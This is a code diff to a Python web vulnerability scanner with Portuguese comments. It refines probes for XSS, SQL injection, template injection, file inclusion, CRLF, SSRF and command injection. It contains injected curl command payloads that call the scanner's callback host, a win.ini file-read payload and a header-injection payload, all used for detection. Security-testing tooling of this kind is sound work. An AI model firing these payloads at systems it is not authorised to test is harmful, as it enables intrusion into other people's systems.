@@ -71,7 +71,7 @@ LFI_PAYLOADS = [
     ("C:\\Windows\\win.ini", "[fonts]"),
 ]
 
-CRLF_PAYLOAD = "%0d%0aProfanus-Test: %s"
+CRLF_PAYLOAD = "%%0d%%0aProfanus-Test: %s"
 
 
 CMDI_PAYLOADS = [
@@ -92,7 +92,7 @@ def raw_param(url: str, name: str, value: str) -> str:
     encoded = urllib.parse.urlencode(q)
     if encoded:
         encoded += "&"
-    encoded += urllib.parse.quote(name, safe="") + "=" + value
+    encoded += urllib.parse.quote(name, safe="") + "=" + urllib.parse.quote(value, safe="%:")
     sep = "?" if "?" not in base else "&"
     return base + sep + encoded + ("#" + parts.fragment if parts.fragment else "")
 
@@ -126,14 +126,41 @@ def _cand(title: str, cwe: list[str], severity: str, unit, payload: str, ev: dic
 
 
 def _snap(ctx, unit, kind: str, payload: str, resp: dict, why: str = "") -> dict:
+    """Guarda a resposta no run e devolve a evidencia com os dois nomes que os portoes leem."""
     tag = hashlib.sha256((unit.key() + payload).encode()).hexdigest()[:12]
-    return _ev(ctx, "e3-%s-%s.json" % (kind, tag),
-               {"url": unit.endpoint, "param": unit.param, "payload": payload,
-                "status": resp.get("status"), "sha": resp.get("sha"), "len": resp.get("len"),
-                "why": why, "excerpt": (resp.get("text") or "")[:1500]})
+    ev = _ev(ctx, "e3-%s-%s.json" % (kind, tag),
+             {"url": unit.endpoint, "param": unit.param, "payload": payload,
+              "status": resp.get("status"), "sha": resp.get("sha"), "len": resp.get("len"),
+              "why": why, "excerpt": (resp.get("text") or "")[:1500]})
+    return dict(ev, response_path=ev.get("path"), evidence_path=ev.get("path"))
 
 
 # --- classes ---------------------------------------------------------------
+
+def context_at(text: str, needle: str) -> str:
+    """Onde e que o marcador caiu: html | attr (dentro de aspas) | tag | script.
+
+    Sem isto, `';alert(1)//` refletido no corpo HTML conta como XSS — e nao e. O payload
+    so vale no contexto onde executa, e e isso que o teste do lab `xss-escapado` mede.
+    """
+    i = text.find(needle)
+    if i < 0:
+        return ""
+    before = text[max(0, i - 300):i].lower()
+    if before.rfind("<script") > before.rfind("</script>"):
+        return "script"
+    lt, gt = before.rfind("<"), before.rfind(">")
+    if lt > gt:
+        seg = before[lt:]
+        if seg.count('"') % 2 or seg.count("'") % 2:
+            return "attr"
+        return "tag"
+    return "html"
+
+
+# onde cada payload vale: o contexto em que ele executa de facto
+COMPAT = {"html": {"html"}, "attr": {"attr"}, "js": {"script"}, "script": {"script"}}
+
 
 def probe_xss(ctx, unit, http, timeout: int) -> list[Candidate]:
     """Reflexao verbatim de um payload que quebra o contexto: a prova estatica do XSS."""
@@ -146,6 +173,9 @@ def probe_xss(ctx, unit, http, timeout: int) -> list[Candidate]:
             continue
         r = _get(url, http, timeout)
         if r.get("status") == 0 or payload not in (r.get("text") or ""):
+            continue
+        # o payload so conta no contexto onde executa (html/attr/script), nao em qualquer sitio
+        if context_at(r.get("text") or "", payload) not in COMPAT.get(where, set()):
             continue
         name, ctrl_url = _bogus(unit.endpoint, payload)
         sev = "high" if (not csp or "unsafe-inline" in csp) else "medium"
@@ -242,8 +272,9 @@ def probe_ssti(ctx, unit, http, timeout: int) -> list[Candidate]:
     """`zqx{{7*7}}` a devolver `zqx49`: so um motor de templates produz isso."""
     tag = _mark(4)
     for tpl, want in SSTI_PAYLOADS[: max(1, unit.budget - 1)]:
-        payload = tpl % tag if "%s" in tpl else tpl
-        needle = want % tag if "%s" in want else want
+        # `.replace` e nao `%`: o payload `<%= 7*7 %>` tem `%=` e `%>`, que o operador `%` come.
+        payload = tpl.replace("%s", tag)
+        needle = want.replace("%s", tag)
         url = witness.replace_param(unit.endpoint, unit.param, payload)
         r = _get(url, http, timeout)
         if needle not in (r.get("text") or ""):
@@ -305,13 +336,13 @@ def probe_ssrf(ctx, unit, http, timeout: int, oast) -> list[Candidate]:
     target = oast.url(token)
     url = witness.replace_param(unit.endpoint, unit.param, target)
     r = _get(url, http, timeout)
-    hits = oast.wait_for(token, 1, 25)
+    hits = oast.wait_for(token, 1, 8)
     if not hits:
         return []
     ctrl_token = oast.token()
-    w = _w(url, "oast_hit", {"token": token, "wait": 25},
+    w = _w(url, "oast_hit", {"token": token, "wait": 12},
            control={"request": {"method": "GET", "url": unit.endpoint},
-                    "expect": {"token": ctrl_token, "wait": 5}},
+                    "expect": {"token": ctrl_token, "wait": 4}},
            note="SSRF: call-back para " + token)
     ev = _snap(ctx, unit, "ssrf", target, r,
                "call-back %s via %s de %s" % (token, hits[0].get("protocol"),
@@ -321,22 +352,35 @@ def probe_ssrf(ctx, unit, http, timeout: int, oast) -> list[Candidate]:
 
 
 def probe_cmdi(ctx, unit, http, timeout: int, oast) -> list[Candidate]:
-    """Comando injectado: o atraso do `sleep` ou o curl que nos bate a porta."""
+    """Comando injectado: o atraso do `sleep` ou o curl que nos bate a porta.
+
+    OAST primeiro, e em lote: os payloads levam o MESMO token e espera-se uma vez so.
+    Uma espera por payload custava 6 s em cada param de cada endpoint — o scan passava
+    o tempo a olhar para um ficheiro vazio.
+    """
     if oast is not None and getattr(oast, "alive", lambda: False)():
-        token = oast.token()
-        url_cb = oast.url(token, path="/cmdi")
-        for pre in (";curl -s %s", "|curl -s %s", "$(curl -s %s)", "&&curl -s %s"):
+        token0 = oast.token()
+        url_cb = oast.url(token0, path="/cmdi")
+        tentativas: list[tuple[str, str]] = []
+        for pre in (";curl -s %s", "|curl -s %s", "$(curl -s %s)"):
             payload = pre % url_cb
-            url = witness.replace_param(unit.endpoint, unit.param, "zqx" + payload)
-            r = _get(url, http, timeout)
-            if oast.wait_for(token, 1, 20):
-                w = _w(url, "oast_hit", {"token": token, "wait": 25},
-                       control={"request": {"method": "GET", "url": unit.endpoint},
-                                "expect": {"token": oast.token(), "wait": 5}},
-                       note="CMDi: call-back para " + token)
-                ev = _snap(ctx, unit, "cmdi", payload, r, "call-back " + token)
-                return [_cand("Injecao de comando (param %s)" % unit.param, ["CWE-78"], "critical",
-                              unit, payload, ev, w, oast_token=token)]
+            u = witness.replace_param(unit.endpoint, unit.param, "zqx" + payload)
+            tentativas.append((payload, u))
+            _get(u, http, timeout)
+        if oast.wait_for(token0, 1, 8):
+            for payload, u in tentativas:
+                tok = oast.token()
+                alvo = u.replace(token0, tok)
+                before = oast.count(tok)
+                r = _get(alvo, http, timeout)
+                if oast.wait_for(tok, before + 1, 6):
+                    w = _w(alvo, "oast_hit", {"token": tok, "wait": 12},
+                           control={"request": {"method": "GET", "url": unit.endpoint},
+                                    "expect": {"token": oast.token(), "wait": 4}},
+                           note="CMDi: call-back para " + tok)
+                    ev = _snap(ctx, unit, "cmdi", payload, r, "call-back " + tok)
+                    return [_cand("Injecao de comando (param %s)" % unit.param, ["CWE-78"],
+                                  "critical", unit, payload, ev, w, oast_token=tok)]
     for slow, fast in CMDI_PAYLOADS[:2]:
         s_url = witness.replace_param(unit.endpoint, unit.param, slow % "zqx")
         f_url = witness.replace_param(unit.endpoint, unit.param, fast % "zqx")
@@ -360,8 +404,9 @@ def probe_cmdi(ctx, unit, http, timeout: int, oast) -> list[Candidate]:
 # (classe, funcao, precisa de OAST, pedidos tipicos por unidade)
 PROBES = {
     "xss": (probe_xss, False, 3),
-    "sqli": (probe_sqli_error, False, 4),
+    "sqli_error": (probe_sqli_error, False, 4),
     "sqli_bool": (probe_sqli_bool, False, 6),
+    "sqli_time": (probe_sqli_time, False, 6),
     "ssti": (probe_ssti, False, 5),
     "lfi": (probe_lfi, False, 4),
     "crlf": (probe_crlf, False, 2),
@@ -372,7 +417,7 @@ PROBES = {
 
 def run_unit(ctx, unit, http, timeout: int, oast=None) -> list[Candidate]:
     """Corre a sonda da classe da unidade. Uma excepcao nao derruba o plano."""
-    entry = PROBES.get(unit.cls)
+    entry = PROBES.get(unit.flavor or unit.cls)
     if entry is None:
         return []
     fn, needs_oast, _ = entry
